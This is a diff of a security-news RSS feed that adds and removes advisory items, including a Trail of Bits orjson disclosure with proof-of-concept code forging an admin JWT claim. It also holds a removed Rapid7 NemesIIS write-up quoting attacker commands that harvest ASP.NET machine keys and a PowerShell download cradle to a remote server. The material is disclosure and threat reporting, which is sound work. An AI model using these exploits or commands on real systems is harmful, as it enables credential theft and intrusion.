@@ -9,12 +9,155 @@
             <link>https://sentrydigest.ricomanifesto.com/</link>
         </image>
         <generator>RSS for Node</generator>
-        <lastBuildDate>Thu, 10 Dec 2026 09:12:12 GMT</lastBuildDate>
+        <lastBuildDate>Thu, 10 Dec 2026 12:16:01 GMT</lastBuildDate>
         <atom:link href="https://sentrydigest.ricomanifesto.com/feed.xml" rel="self" type="application/rss+xml"/>
-        <pubDate>Thu, 10 Dec 2026 09:12:12 GMT</pubDate>
+        <pubDate>Thu, 10 Dec 2026 12:16:01 GMT</pubDate>
         <language><![CDATA[en]]></language>
         <ttl>180</ttl>
-        <comment>News aggregated from: Bleeping Computer, The Hacker News, Dark Reading, Unit 42, Field Effect, Huntress, Cloudflare Security, SANS Internet Storm Center, Wiz Research, CISA Cybersecurity Advisories, Rapid7, SOCRadar</comment>
+        <comment>News aggregated from: Bleeping Computer, Trail of Bits, SOCRadar, Dark Reading, The Hacker News, SANS Internet Storm Center, Cloudflare Security, Unit 42, Field Effect, Huntress, Wiz Research, CISA Cybersecurity Advisories</comment>
+        <item>
+            <title><![CDATA[ChatGPT web and Codex are experiencing outages, OpenAI is rolling out a fix]]></title>
+            <description><![CDATA[ChatGPT is experiencing elevated errors on the web, with users reporting difficulties loading conversations, accessing Projects, GPTs, and other features. OpenAI has also confirmed problems affecting Codex Web…]]></description>
+            <link>https://www.bleepingcomputer.com/news/artificial-intelligence/chatgpt-web-and-codex-are-experiencing-outages-openai-is-rolling-out-a-fix/</link>
+            <guid isPermaLink="false">https://www.bleepingcomputer.com/news/artificial-intelligence/chatgpt-web-and-codex-are-experiencing-outages-openai-is-rolling-out-a-fix/</guid>
+            <category><![CDATA[Bleeping Computer]]></category>
+            <dc:creator><![CDATA[Bleeping Computer]]></dc:creator>
+            <pubDate>Thu, 10 Dec 2026 12:15:11 GMT</pubDate>
+            <dc:source>Bleeping Computer</dc:source>
+            <dc:date>2026-12-10</dc:date>
+        </item>
+        <item>
+            <title><![CDATA[Unpatched critical vulnerabilities in orjson]]></title>
+            <description><![CDATA[Unpatched vulnerabilities in orjson, a Python library for working with JSON, can allow arbitrary code execution when serializing untrusted data and allow attackers to alter what an application reads when parsing untrusted JSON. Trail of Bits and OpenAI independently found vulnerabilities in the library, and both teams demonstrated code execution in their tests. We consider these vulnerabilities to be a severe risk, as about 3,000 packages depend on orjson directly and 17,000 depend on it indirectly; the library is downloaded around eight million times per day. There is no patched upstream release of orjson. Despite repeated outreach attempts, the maintainer did not acknowledge or fix these vulnerabilities. Starting on August 6, 2026, Trail of Bits reached out to the maintainer twice, and OpenAI and CERT also tried to make contact. Seth Larson from the Python Software Foundation received only a single reply from the maintainer, and followed up several times. Meanwhile, the maintainer shipped two new orjson releases without fixing the reported issues. If you use orjson, migrate to the Python standard library’s json module or to pydantic_core if they meet your performance and API needs. If you can’t switch right away, use meteorjson, our temporary fork, while you plan a longer-term migration. Affected versions include the latest orjson 3.13.0 version, the entire 3.12.x and 3.11.x series, and releases going back at least to orjson 3.10.6 (released in July 2024). Older versions may also be affected, so do not downgrade as a workaround. What we demonstrated The vulnerabilities we found are exploitable under real-world conditions. The video below shows one of these exploits in a demo app: Video: An orjson exploit in a demo app Meanwhile, a cache-poisoning deserialization vulnerability offers a pathway to privilege escalation. OpenAI researchers discovered that a weak hash function in an orjson key-value caching optimization can be misused to forge or rewrite JSON payloads, both within a single deserialization operation and in a persistent fashion between multiple separate deserializations. Consider this example of orjson being used to process JWT payloads. The attacker is able to exploit the deserialization vulnerability to effectively forge a valid admin JWT token: import json, jwt, secrets # jwt from PyJWT import orjson jwt_key = secrets.token_bytes(32) # say the attacker can control a key name in the JWT payload, # either partially (e.g. a suffix) or fully attacker_chosen = "tkim2bobgfja6gmln7n" claims = {"admin": False, f"group:{attacker_chosen}": True} # the attacker obtains a valid JWT for that payload token = jwt.encode(claims, jwt_key, algorithm="HS256") # the JWT is valid; deserializing with `json` produces the expected result. # but orjson's deserialization erroneously gives the user admin permissions! payload = jwt.api_jws.decode(token, jwt_key, algorithms=["HS256"]) print(json.loads(payload)) # {'admin': False, 'group:tkim2bobgfja6gmln7n': True} print(orjson.loads(payload)) # {'admin': True} The orjson deserialization cache persists data across deserialization operations. Attackers can abuse the vulnerability we identified to induce collisions, evictions, and overwrites of cached key-values at will. This results in an extraordinary ability to manipulate the data deserialized from both attackers’ own requests, as well as requests from innocent users: import orjson # an earlier request puts "admin" in the worker's key cache orjson.loads(b'{"admin":false}') # a later request sends an unrelated key # which is deserialized as "admin"! print(orjson.loads(b'{"group:tkim2bobgfja6gmln7n":true}')) # {'admin': True} Our teams discovered these vulnerabilities using GPT-5.6, GPT-6, and GPT-6 Cyber. What meteorjson changes While we recommend migrating to the Python standard library’s json module or to pydantic_core, these options also come with performance and API considerations: orjson is approximately ten times faster than the standard JSON library in Python, and has built-in support for NumPy types (which is not built into other libraries). Because our attempts to collaborate with the maintainer were unsuccessful, and because some workloads depend on orjson’s capabilities, we chose to create meteorjson, a temporary fork. We will continue to patch other bugs as they’re discovered. meteorjson preserves the same API as orjson 3.13, and we tested it against major downstream dependencies. Its changes are limited to fixes for the vulnerabilities we found in the original orjson project (as well as some CI improvements). We also added a threat model based on the explicit trust boundaries assumed by the project. From now until May 31, 2027, Trail of Bits will fix confirmed security vulnerabilities in meteorjson, regardless of whether we discover them or receive reports from other researchers. We will consider porting new changes from upstream during our maintenance period if their usefulness justifies the time investment. Contact us if you’d like to discuss contributions or longer-term maintenance. Migrating to meteorjson You can install our migrate-orjson-to-meteorjson skill from our skills repository to ask your agent to perform the migration automatically for you. If you’d prefer to do it manually, first update your imports: # Linux (GNU sed) find . -type f -name '*.py' -exec sed -E -i \ -e 's/^([[:space:]]*)import[[:space:]]+orjson([[:space:]]*(#.*)?)$/\1import meteorjson as orjson\2/' \ -e 's/^([[:space:]]*)from[[:space:]]+orjson[[:space:]]+import([[:space:]]+)/\1from meteorjson import\2/' \ {} + # macOS find . -type f -name '*.py' -exec sed -E -i '' \ -e 's/^([[:space:]]*)import[[:space:]]+orjson([[:space:]]*(#.*)?)$/\1import meteorjson as orjson\2/' \ -e 's/^([[:space:]]*)from[[:space:]]+orjson[[:space:]]+import([[:space:]]+)/\1from meteorjson import\2/' \ {} + The command searches for every Python file in the project, and then replaces the import using two rules: import orjson → import meteorjson as orjson from orjson import → from meteorjson import Update other import forms manually, including aliased imports and imports containing multiple modules on a single line. Also, review the changes because these commands can also modify matching text inside multiline strings. Update your project’s dependencies too. If you use uv, run the following commands: uv add meteorjson uv remove orjson Or for requirements.txt: # Linux (GNU sed) sed -E -i \ 's/^[[:space:]]*orjson([[:space:]]|\[|[<>=!~;@#]|$).*/meteorjson>=3.12,<4/' \ requirements.txt # macOS sed -E -i '' \ 's/^[[:space:]]*orjson([[:space:]]|\[|[<>=!~;@#]|$).*/meteorjson>=3.12,<4/' \ requirements.txt While the command above should work in general, we recommend reviewing the changes and running your project’s entire test suite before publishing. Checking for transitive dependencies that use orjson After installing your project, run the following commands to check whether any of its transitive dependencies still require orjson: # With uv uv tree --frozen --invert --package orjson # With pip (assume inside virtual environment) python3 -m pip show orjson | grep "Required-by: " In the uv output, look for packages that depend on orjson. In the pip output, check whether the Required-by field lists any packages. If it does, look for an updated release of those packages that no longer requires orjson. If no suitable update is available, you can try a temporary compatibility shim. It installs an import hook that redirects orjson imports to meteorjson, including imports from third-party packages. The shim can fail if, for example, orjson loads before the hook runs, another import hook interferes, or a dependency relies on an API incompatible with orjson 3.13.0, among other reasons. # With uv uv add 'meteorjson[orjson]' # With pip python3 -m pip install 'meteorjson[orjson]' However, redirecting imports does not remove the original orjson package. If you use uv and want to exclude it from dependency resolution, add the following setting under [tool.uv] in pyproject.toml: [tool.uv] exclude-dependencies = ["orjson"] Then, sync and verify that the original package is no longer installed. What happens after the maintenance window closes? Trail of Bits will maintain meteorjson through May 31, 2027. We will explore transferring maintenance to another organization or finding a more sustainable way to support the fork. Neither ongoing support nor a handoff is guaranteed, so plan to migrate off meteorjson before the maintenance window closes. If you would like to discuss taking over the maintenance of meteorjson, or if you want help working through security reports for your own project, you can contact Trail of Bits. Acknowledgements We would like to thank everyone who helped with the disclosure or offered feedback on this post—in particular, Seth Larson, Jacob Finkelman, Vijay Sarvepalli, Facundo Tuesca, William Woodruff, Zanie Blue, Konstantin Schütze, Ee Durbin, Pieter Hooimeijer, Jelle Zijlstra, Kevin Liu, Charlie Marsh, Jamie Brim, Mikhail Sosonkin, and Drew Hintz. We would also like to acknowledge the hard work and dedication of open-source maintainers. Appendix: Disclosure timeline The disclosure timeline was as follows: July 25, 2026: Trail of Bits discovers the issue in orjson. August 6, 2026: Trail of Bits sends the first disclosure email to the orjson maintainer. August 14, 2026: Release of orjson 3.12.0 with a refactor of the code, but without fixing the issue. August 19, 2026: OpenAI independently discovers issues in orjson and contacts security engineers Jacob Finkelman (Rust Foundation) and Seth Larson (Python Software Foundation) for coordination help. August 19, 2026: Seth Larson sends an initial message to the maintainer about discovered vulnerabilities and requests a threat model. August 24, 2026: Seth Larson sends a follow-up. August 26, 2026: Seth Larson receives a reply from the maintainer. However, the maintainer neither confirms the vulnerabilities nor shares a threat model. Seth follows up the same day, requesting a threat model and asking whether the vulnerability reports would be accepted. September 4, 2026: Seth Larson follows up again. September 8, 2026: Seth Larson follows up and sets a November 17, 2026 deadline for the advisory. September 24, 2026: Trail of Bits follows up. September 29, 2026: Seth Larson follows up again. October 7, 2026: Release of orjson 3.13.0, without acknowledgment or fixes of the identified issues. October 14, 2026: Seth Larson follows up after the 3.13.0 release. October 15, 2026: OpenAI CNA assigns CVE-2026-111182, CVE-2026-111186, and CVE-2026-111189. October 26, 2026: Beginning of the disclosure process with CERT.org. November 2, 2026: CERT.org acknowledges the issues and assigns two CVE identifiers: CVE-2026-120505 and CVE-2026-120506. They also state that they were unable to reach the maintainer. November 17, 2026: Deadline expires without a further reply from the maintainer, 103 days from Trail of Bits’ disclosure and 90 days from OpenAI’s. November 23, 2026: OpenAI and Trail of Bits connect the independent discoveries and begin collaborating. December 10, 2026: Release of the public disclosure.]]></description>
+            <link>https://blog.trailofbits.com/2026/12/10/unpatched-critical-vulnerabilities-in-orjson/</link>
+            <guid isPermaLink="false">https://blog.trailofbits.com/2026/12/10/unpatched-critical-vulnerabilities-in-orjson/</guid>
+            <category><![CDATA[Trail of Bits]]></category>
+            <dc:creator><![CDATA[Trail of Bits]]></dc:creator>
+            <pubDate>Thu, 10 Dec 2026 12:00:00 GMT</pubDate>
+            <dc:source>Trail of Bits</dc:source>
+            <dc:date>2026-12-10</dc:date>
+        </item>
+        <item>
+            <title><![CDATA[IIS2Bleed (CVE-2026-145705) Leaks IIS machineKeys, Opens Path to RCE]]></title>
+            <description><![CDATA[IIS2Bleed, tracked as CVE-2026-145705, is an out-of-bounds read in the Windows HTTP.sys driver that lets an unauthenticated attacker pull memory from an IIS server over HTTP/2 or HTTP/3. Microsoft classifies it as information disclosure, but the researchers behind it showed that on some ASP.NET sites the leak exposes web.config and an explicit machineKey, which is…]]></description>
+            <link>https://socradar.io/blog/iis2bleed-cve-2026-145705-http-sys-iis-machinekey-leak/</link>
+            <guid isPermaLink="false">https://socradar.io/blog/iis2bleed-cve-2026-145705-http-sys-iis-machinekey-leak/</guid>
+            <category><![CDATA[SOCRadar]]></category>
+            <dc:creator><![CDATA[SOCRadar]]></dc:creator>
+            <pubDate>Thu, 10 Dec 2026 11:24:49 GMT</pubDate>
+            <dc:source>SOCRadar</dc:source>
+            <dc:date>2026-12-10</dc:date>
+        </item>
+        <item>
+            <title><![CDATA[Glucose Monitor Bugs Could Open Door to Fatal Overdoses]]></title>
+            <description><![CDATA[Diabetes monitors can be hacked, but certain Chinese IoT vendors aren't rushing to fix them. This poses a real, if not likely, risk to diabetes patients, especially those using automatic insulin pumps.]]></description>
+            <link>https://www.darkreading.com/vulnerabilities-threats/glucose-monitor-bugs-fatal-overdoses</link>
+            <guid isPermaLink="false">https://www.darkreading.com/vulnerabilities-threats/glucose-monitor-bugs-fatal-overdoses</guid>
+            <category><![CDATA[Dark Reading]]></category>
+            <dc:creator><![CDATA[Dark Reading]]></dc:creator>
+            <pubDate>Thu, 10 Dec 2026 11:20:00 GMT</pubDate>
+            <dc:source>Dark Reading</dc:source>
+            <dc:date>2026-12-10</dc:date>
+        </item>
+        <item>
+            <title><![CDATA[The Hacker's Toolkit Is Already on Your Endpoints — This Webinar Shows How to Spot It]]></title>
+            <description><![CDATA[Your security team sees PowerShell running on an endpoint. It's a legitimate Windows utility, used every day by IT administrators. But this time, it could be an attacker. How would your team tell the difference? In Bitdefender's 2025 analysis of 700,000 incidents, living-off-the-land (LOTL) binaries appeared in 84% of attacks. Yet malicious activity represents only a tiny fraction of everyday…]]></description>
+            <link>https://thehackernews.com/2026/12/the-hackers-toolkit-is-already-on-your.html</link>
+            <guid isPermaLink="false">https://thehackernews.com/2026/12/the-hackers-toolkit-is-already-on-your.html</guid>
+            <category><![CDATA[The Hacker News]]></category>
+            <dc:creator><![CDATA[The Hacker News]]></dc:creator>
+            <pubDate>Thu, 10 Dec 2026 11:19:29 GMT</pubDate>
+            <dc:source>The Hacker News</dc:source>
+            <dc:date>2026-12-10</dc:date>
+        </item>
+        <item>
+            <title><![CDATA[Cisco Secure Email Gateway CVE-2026-131530 Exploited for Root]]></title>
+            <description><![CDATA[Attackers are exploiting CVE-2026-131530, a flaw in the Anti-Spam engine of Cisco Secure Email Gateway that lets an unauthenticated attacker run commands as root by sending a single crafted email. Cisco disclosed the bug on December 9, 2026, saying its Product Security Incident Response Team (PSIRT) became aware of active exploitation this month. CISA added…]]></description>
+            <link>https://socradar.io/blog/cisco-secure-email-gateway-cve-2026-131530-exploited/</link>
+            <guid isPermaLink="false">https://socradar.io/blog/cisco-secure-email-gateway-cve-2026-131530-exploited/</guid>
+            <category><![CDATA[SOCRadar]]></category>
+            <dc:creator><![CDATA[SOCRadar]]></dc:creator>
+            <pubDate>Thu, 10 Dec 2026 11:19:07 GMT</pubDate>
+            <dc:source>SOCRadar</dc:source>
+            <dc:date>2026-12-10</dc:date>
+        </item>
+        <item>
+            <title><![CDATA[F5 Confirms Exploitation of BIG-IP APM RCE and AI Guardrails Flaw]]></title>
+            <description><![CDATA[F5 has confirmed attacks on two vulnerabilities: a critical unauthenticated code execution flaw in BIG-IP Access Policy Manager (APM) and a server-side request forgery (SSRF) bug in its AI Guardrails and AI Red Team products. F5 says it has learned that both have been exploited, but it has not described the attacks, named an actor…]]></description>
+            <link>https://socradar.io/blog/f5-big-ip-apm-cve-2026-145717-ai-guardrails-exploited/</link>
+            <guid isPermaLink="false">https://socradar.io/blog/f5-big-ip-apm-cve-2026-145717-ai-guardrails-exploited/</guid>
+            <category><![CDATA[SOCRadar]]></category>
+            <dc:creator><![CDATA[SOCRadar]]></dc:creator>
+            <pubDate>Thu, 10 Dec 2026 11:07:31 GMT</pubDate>
+            <dc:source>SOCRadar</dc:source>
+            <dc:date>2026-12-10</dc:date>
+        </item>
+        <item>
+            <title><![CDATA[Microsoft fixes printing issues triggered by security updates]]></title>
+            <description><![CDATA[Microsoft has fixed a known issue that breaks printing for documents with complex formatting after installing the November 2026 Windows security updates…]]></description>
+            <link>https://www.bleepingcomputer.com/news/microsoft/microsoft-fixes-printing-issues-caused-by-november-windows-security-updates/</link>
+            <guid isPermaLink="false">https://www.bleepingcomputer.com/news/microsoft/microsoft-fixes-printing-issues-caused-by-november-windows-security-updates/</guid>
+            <category><![CDATA[Bleeping Computer]]></category>
+            <dc:creator><![CDATA[Bleeping Computer]]></dc:creator>
+            <pubDate>Thu, 10 Dec 2026 10:52:26 GMT</pubDate>
+            <dc:source>Bleeping Computer</dc:source>
+            <dc:date>2026-12-10</dc:date>
+        </item>
+        <item>
+            <title><![CDATA[Hackers Turn OpenCode AI Coding Agent Into an Attack Tool Using Fake CAPTCHAs]]></title>
+            <description><![CDATA[Microsoft haș disclosed details of a ClickFix campaign targeting cryptocurrency users to install a malicious browser extension and abuse a legitimate artificial intelligence (AI) coding agent. "The campaign uses a fake CAPTCHA to instruct targets to paste a PowerShell command into the Windows Run dialog box," the tech giant said. "The command downloads an installer that adds a malicious PDF…]]></description>
+            <link>https://thehackernews.com/2026/12/hackers-turn-opencode-ai-coding-agent.html</link>
+            <guid isPermaLink="false">https://thehackernews.com/2026/12/hackers-turn-opencode-ai-coding-agent.html</guid>
+            <category><![CDATA[The Hacker News]]></category>
+            <dc:creator><![CDATA[The Hacker News]]></dc:creator>
+            <pubDate>Thu, 10 Dec 2026 10:45:54 GMT</pubDate>
+            <dc:source>The Hacker News</dc:source>
+            <dc:date>2026-12-10</dc:date>
+        </item>
+        <item>
+            <title><![CDATA[ISC Stormcast For Thursday, December 10th, 2026 https://isc.sans.edu/podcastdetail/10212, (Thu, Dec 10th)]]></title>
+            <description><![CDATA[(c) SANS Internet Storm Center. https://isc.sans.edu Creative Commons Attribution-Noncommercial 3.0 United States License.]]></description>
+            <link>https://isc.sans.edu/diary/rss/33598</link>
+            <guid isPermaLink="false">https://isc.sans.edu/diary/rss/33598</guid>
+            <category><![CDATA[SANS Internet Storm Center]]></category>
+            <dc:creator><![CDATA[SANS Internet Storm Center]]></dc:creator>
+            <pubDate>Thu, 10 Dec 2026 10:35:11 GMT</pubDate>
+            <dc:source>SANS Internet Storm Center</dc:source>
+            <dc:date>2026-12-10</dc:date>
+        </item>
+        <item>
+            <title><![CDATA[Cloudflare’s forced withdrawal of 1.1.1.1 from Belgium]]></title>
+            <description><![CDATA[On January 2, 2027, as a result of a recent court order, Cloudflare will stop offering its public DNS resolver 1.1.1.1 to users in Belgium. We have serious concerns about the impact this will have on Internet users in Belgium, and about the broader implications for the open Internet. We are making this announcement now to try to raise awareness of the issue and minimize disruption.]]></description>
+            <link>https://blog.cloudflare.com/1111-withdrawal-from-belgium/</link>
+            <guid isPermaLink="false">https://blog.cloudflare.com/1111-withdrawal-from-belgium/</guid>
+            <category><![CDATA[Cloudflare Security]]></category>
+            <dc:creator><![CDATA[Cloudflare Security]]></dc:creator>
+            <pubDate>Thu, 10 Dec 2026 10:00:00 GMT</pubDate>
+            <dc:source>Cloudflare Security</dc:source>
+            <dc:date>2026-12-10</dc:date>
+        </item>
+        <item>
+            <title><![CDATA[Operation Kleptoparasite: 1.35M Cards Stolen From a Checker]]></title>
+            <description><![CDATA[SOCRadar Threat Research Unit (STRU) identified a payment card theft campaign in which a financially motivated threat actor compromised a commercial card validation service, one of the underground platforms fraudsters pay to test stolen cards, and exfiltrated the cards its customers had submitted, together with the validation result for each. STRU tracks the campaign as…]]></description>
+            <link>https://socradar.io/blog/operation-kleptoparasite-card-checker-breach/</link>
+            <guid isPermaLink="false">https://socradar.io/blog/operation-kleptoparasite-card-checker-breach/</guid>
+            <category><![CDATA[SOCRadar]]></category>
+            <dc:creator><![CDATA[SOCRadar]]></dc:creator>
+            <pubDate>Thu, 10 Dec 2026 09:45:45 GMT</pubDate>
+            <dc:source>SOCRadar</dc:source>
+            <dc:date>2026-12-10</dc:date>
+        </item>
+        <item>
+            <title><![CDATA[Cisco warns of new Secure Email Gateway zero-day exploited in attacks]]></title>
+            <description><![CDATA[Cisco warned customers to patch an actively exploited AsyncOS zero-day flaw that lets attackers gain root-level command execution on Secure Email Gateways…]]></description>
+            <link>https://www.bleepingcomputer.com/news/security/cisco-warns-of-new-secure-email-gateway-zero-day-exploited-in-attacks/</link>
+            <guid isPermaLink="false">https://www.bleepingcomputer.com/news/security/cisco-warns-of-new-secure-email-gateway-zero-day-exploited-in-attacks/</guid>
+            <category><![CDATA[Bleeping Computer]]></category>
+            <dc:creator><![CDATA[Bleeping Computer]]></dc:creator>
+            <pubDate>Thu, 10 Dec 2026 09:44:22 GMT</pubDate>
+            <dc:source>Bleeping Computer</dc:source>
+            <dc:date>2026-12-10</dc:date>
+        </item>
         <item>
             <title><![CDATA[Microsoft confirms Bluetooth issues after December Windows updates]]></title>
             <description><![CDATA[Microsoft has confirmed that this month's Windows 11 KB5135566 security update is causing Bluetooth issues that prevent users from making calls using hands-free devices…]]></description>
@@ -365,149 +508,6 @@
             <dc:creator><![CDATA[CISA Cybersecurity Advisories]]></dc:creator>
             <pubDate>Wed, 09 Dec 2026 12:00:00 GMT</pubDate>
             <dc:source>CISA Cybersecurity Advisories</dc:source>
-            <dc:date>2026-12-09</dc:date>
-        </item>
-        <item>
-            <title><![CDATA[Microsoft resolves SQL Server issues caused by Windows updates]]></title>
-            <description><![CDATA[Microsoft has fixed a known issue that triggers SQL Server performance and stability problems after installing Windows updates released since the October 2026 Patch Tuesday…]]></description>
-            <link>https://www.bleepingcomputer.com/news/microsoft/microsoft-resolves-sql-server-issues-caused-by-windows-updates/</link>
-            <guid isPermaLink="false">https://www.bleepingcomputer.com/news/microsoft/microsoft-resolves-sql-server-issues-caused-by-windows-updates/</guid>
-            <category><![CDATA[Bleeping Computer]]></category>
-            <dc:creator><![CDATA[Bleeping Computer]]></dc:creator>
-            <pubDate>Wed, 09 Dec 2026 11:56:28 GMT</pubDate>
-            <dc:source>Bleeping Computer</dc:source>
-            <dc:date>2026-12-09</dc:date>
-        </item>
-        <item>
-            <title><![CDATA[NemesIIS - Critical ASP.NET Remote Code Execution Vulnerability (CVE-2026-142748): Everything you need to know]]></title>
-            <description><![CDATA[Detect and mitigate NemesIIS (CVE-2026-142748): A remote code execution vulnerability in Microsoft .NET Framework runtime compilation.]]></description>
-            <link>https://www.wiz.io/blog/cve-2026-142748-asp-net-framework-remote-code-execution-vulnerability</link>
-            <guid isPermaLink="false">https://www.wiz.io/blog/cve-2026-142748-asp-net-framework-remote-code-execution-vulnerability</guid>
-            <category><![CDATA[Wiz Research]]></category>
-            <dc:creator><![CDATA[Wiz Research]]></dc:creator>
-            <pubDate>Wed, 09 Dec 2026 11:55:05 GMT</pubDate>
-            <dc:source>Wiz Research</dc:source>
-            <dc:date>2026-12-09</dc:date>
-        </item>
-        <item>
-            <title><![CDATA[The Top 5 Predictions for AI Penetration Testing in 2027]]></title>
-            <description><![CDATA[For most of the past decade, enterprises could treat penetration testing as an annual checkpoint because their infrastructure changed slowly enough for a once-a-year snapshot to stay roughly accurate. That is no longer true. As the gap between discovery and exploitation narrows to three days or less, that mismatch shows why security teams need greater validation capabilities and continual…]]></description>
-            <link>https://thehackernews.com/2026/12/the-top-5-predictions-for-ai.html</link>
-            <guid isPermaLink="false">https://thehackernews.com/2026/12/the-top-5-predictions-for-ai.html</guid>
-            <category><![CDATA[The Hacker News]]></category>
-            <dc:creator><![CDATA[The Hacker News]]></dc:creator>
-            <pubDate>Wed, 09 Dec 2026 11:30:00 GMT</pubDate>
-            <dc:source>The Hacker News</dc:source>
-            <dc:date>2026-12-09</dc:date>
-        </item>
-        <item>
-            <title><![CDATA[Critical ASP.NET NemesIIS Flaw Draws Exploitation Attempts Just Hours After Disclosure]]></title>
-            <description><![CDATA[A newly patched critical security flaw impacting classic ASP.NET is already witnessing active exploitation efforts in the wild, less than 24 hours of public disclosure. The vulnerability in question is CVE-2026-142748 (CVSS score: 9.8), a case of unauthenticated remote code execution affecting Microsoft Internet Information Services (IIS) servers that have ASP.NET enabled. .NET 5+ and .NET Core…]]></description>
-            <link>https://thehackernews.com/2026/12/critical-aspnet-nemesiis-flaw-draws.html</link>
-            <guid isPermaLink="false">https://thehackernews.com/2026/12/critical-aspnet-nemesiis-flaw-draws.html</guid>
-            <category><![CDATA[The Hacker News]]></category>
-            <dc:creator><![CDATA[The Hacker News]]></dc:creator>
-            <pubDate>Wed, 09 Dec 2026 11:26:24 GMT</pubDate>
-            <dc:source>The Hacker News</dc:source>
-            <dc:date>2026-12-09</dc:date>
-        </item>
-        <item>
-            <title><![CDATA[Hackers Poison WordPress Plugin Notification Feeds to Plant Hidden Admin Accounts]]></title>
-            <description><![CDATA[Cybersecurity researchers have disclosed details of a software supply chain attack targeting the ExtendThemes ecosystem by poisoning the notification feeds associated with eight WordPress plugins to run malicious JavaScript and create rogue administrator accounts. "The attackers did not modify plugin source code on WordPress.org. Instead, the threat actors poisoned the remote notification feeds…]]></description>
-            <link>https://thehackernews.com/2026/12/hackers-poison-wordpress-plugin.html</link>
-            <guid isPermaLink="false">https://thehackernews.com/2026/12/hackers-poison-wordpress-plugin.html</guid>
-            <category><![CDATA[The Hacker News]]></category>
-            <dc:creator><![CDATA[The Hacker News]]></dc:creator>
-            <pubDate>Wed, 09 Dec 2026 11:07:42 GMT</pubDate>
-            <dc:source>The Hacker News</dc:source>
-            <dc:date>2026-12-09</dc:date>
-        </item>
-        <item>
-            <title><![CDATA[Emperador ransomware uses new SystemKiller tool to disable security]]></title>
-            <description><![CDATA[A relatively new ransomware group called Emperador is using a Microsoft-signed, custom tool called SystemKiller that can disable security products from 30 vendors before encrypting files…]]></description>
-            <link>https://www.bleepingcomputer.com/news/security/emperador-ransomware-uses-new-systemkiller-tool-to-disable-security/</link>
-            <guid isPermaLink="false">https://www.bleepingcomputer.com/news/security/emperador-ransomware-uses-new-systemkiller-tool-to-disable-security/</guid>
-            <category><![CDATA[Bleeping Computer]]></category>
-            <dc:creator><![CDATA[Bleeping Computer]]></dc:creator>
-            <pubDate>Wed, 09 Dec 2026 11:00:00 GMT</pubDate>
-            <dc:source>Bleeping Computer</dc:source>
-            <dc:date>2026-12-09</dc:date>
-        </item>
-        <item>
-            <title><![CDATA[Ivanti warns of max-severity ITSM remote code execution flaw]]></title>
-            <description><![CDATA[​Ivanti has patched a maximum-severity flaw in its IT Service Management (ITSM) platforms that can be exploited to gain remote code execution on unpatched systems…]]></description>
-            <link>https://www.bleepingcomputer.com/news/security/ivanti-warns-of-max-severity-itsm-remote-code-execution-flaw/</link>
-            <guid isPermaLink="false">https://www.bleepingcomputer.com/news/security/ivanti-warns-of-max-severity-itsm-remote-code-execution-flaw/</guid>
-            <category><![CDATA[Bleeping Computer]]></category>
-            <dc:creator><![CDATA[Bleeping Computer]]></dc:creator>
-            <pubDate>Wed, 09 Dec 2026 10:50:25 GMT</pubDate>
-            <dc:source>Bleeping Computer</dc:source>
-            <dc:date>2026-12-09</dc:date>
-        </item>
-        <item>
-            <title><![CDATA[NemesIIS (CVE-2026-142748): Critical Unauthenticated Remote Code Execution In Microsoft .NET Framework]]></title>
-            <description><![CDATA[Overview On December 8, 2026, Microsoft published a security advisory for CVE-2026-142748, a critical code injection vulnerability affecting ASP.NET on Microsoft .NET Framework. The vulnerability, dubbed NemesIIS, has a CVSSv3.1 score of 9.8 and is classified as improper control of generation of code (CWE-94). An unauthenticated attacker can send a specially crafted HTTP request to an affected application that uses ASP.NET runtime compilation, and execute code with the permissions of the web application, without user interaction. CVE-2026-142748 was added to CISA KEV on December 9, 2026. The issue is in the ASP.NET runtime compilation pipeline rather than a specific application. Microsoft notes that third-party applications and frameworks that use this pipeline may also be affected. Microsoft's CVE FAQ states that .NET 5+ and .NET Core are not affected. Searchlight Cyber separately identifies ASP.NET Core as outside the vulnerability's scope. Microsoft's December 8 advisory states that exploitation had not been detected at the time of publication, but assesses future exploitation as more likely. On December 9, GreyNoise reported in-the-wild exploitation, while Previdian and watchTowr reported exploitation attempts. Searchlight Cyber released its full technical analysis after GreyNoise's observation and VulnCheck's publication of proof-of-concept (PoC) material. According to Microsoft, specially crafted characters in a request path can escape compiler directives in source generated during ASP.NET dynamic compilation, enabling unauthenticated remote code execution against vulnerable systems. Given the critical severity, unauthenticated network attack vector, public technical details, and reported exploitation, Rapid7 recommends applying Microsoft’s security updates on an emergency basis, outside of normal patch cycles, and investigating affected internet-facing systems for signs of compromise. On December 9, Rapid7 Intelligence’s Christiaan Beek and Douglas McKee went live to discuss the vulnerability, share what they’ve seen in customer environments, and offer actionable next steps. Watch the replay on LinkedIn here. Rapid7 observed exploitation At all impacted customers, Rapid7 observed the execution of enumeration commands to confirmation exploitation: cmd /c whoami&echo RCE:&set /a <8 digits>-1 cmd /c echo NEMESIIS-RCE:-$&whoami Rapid7 observed the threat actors target machine keys on the impacted servers to establish persistence after a patch. Rapid7 observed activity after the execution of the original enumeration commands wherein a request was sent to the target endpoint which was responsible for the enumeration and collection of ASP.NET machine keys, see sample command line below: C:\Windows\System32\cmd.exe /c (echo NEMESIIStzfn900&findstr /s /i /c:machineKey C:\WINDOWS\Microsoft.NET\Framework64\v4.0.30319\Config\*.config&echo NEMESIIStzfn901&findstr /s /i /c:machineKey C:\WINDOWS\Microsoft.NET\Framework\v4.0.30319\Config\*.config&echo NEMESIIStzfn902&whoami /user&echo NEMESIIStzfn903® query HKLM\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0\AutoGenKeys /s) > C:\WINDOWS\TEMP\o_yvsho6.txt 2>&1 The output file was retrieved and confirmed to hold data such as the SID of the compromised entity, along with the full AutoGenKeyV4 Machine key, which could be used for further exploitation/persistence within the target network. findstr /s /i /c:machineKey C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Config\*.config reg query HKLM\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0\AutoGenKeys /s C:\Windows\TEMP\o_<6 chars>.txt Cobalt Strike deployment In some environments, Rapid7 observed the threat actor execute PowerShell to initiate a connection to a remote server: (IEX ((new-object net.webclient).downloadstring('hxxp[://]38.33.137.165:30858/Wmdrb')) Rapid7 acquired the script and observed an obfuscated loader which is designed to execute a second stage PowerShell script in memory. Rapid7 acquired the second stage payload and determined it to be a shellcode runner - responsible for injecting a Cobalt Strike beacon into the following processes: spawnto_x86 - '%windir%\\syswow64\\svchost.exe -k wksvc' pawnto_x64 - '%windir%\\sysnative\\werfault.exe' Rapid7 determined this specific beacon communicates via POST requests to the Command and Control (C2) server: 